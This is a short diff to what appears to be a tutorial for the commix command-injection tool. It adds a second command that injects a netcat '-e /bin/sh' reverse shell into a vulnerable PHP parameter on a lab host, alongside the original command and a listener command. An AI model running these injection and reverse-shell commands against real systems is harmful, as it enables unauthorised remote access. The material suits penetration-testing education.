@@ -68,6 +68,10 @@ In a separate shell, run :
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="nc -e /bin/sh 192.168.178.3 1234"`
 
+or
+
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?addr=INJECT_HERE" --os-cmd="/bin/nc.traditional -e /bin/sh 192.168.178.3 1234"`
+
 **Step 3. Enjoy netcat reverse shell.**
 ```
 root@kali:~/commix# nc -lvp 1234
